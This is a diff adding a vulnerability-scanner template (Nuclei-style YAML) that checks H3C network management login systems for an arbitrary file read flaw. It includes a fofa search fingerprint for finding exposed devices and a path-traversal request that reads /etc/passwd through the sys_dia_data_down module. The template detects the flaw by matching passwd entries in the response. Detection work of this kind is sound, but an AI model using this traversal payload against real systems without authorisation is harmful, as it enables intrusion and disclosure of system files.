@@ -1,0 +1,25 @@
+id: h3c-jquery-172-file-read
+info:
+    name: H3C 用户网管登录系统 jQuery-1.7.2 存在任意文件读取
+    author: xlens
+    severity: high
+    description: |-
+        h3c用户网管登录系统jQuery-1.7.2存在任意文件读取漏洞，其1.7.2版本的sys_dia_data_down模块存在任意文件读取漏洞，攻击者可通过前台读取任意文件。
+        fofa: body="webui/js/jquerylib/jquery-1.7.2.min.js"
+    reference:
+        - https://mp.weixin.qq.com/s/PnFzkwH4NZ0FhkKQ73l1IQ
+    tags: xlens-seed,h3c-jquery-172-file-read,cve,cve2023,fileread,h3c
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/webui/?file_name=../../../../../etc/passwd&g=sys_dia_data_down'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: regex
+          part: body
+          regex:
+            - 'root:.*?:[0-9]*:[0-9]*:'
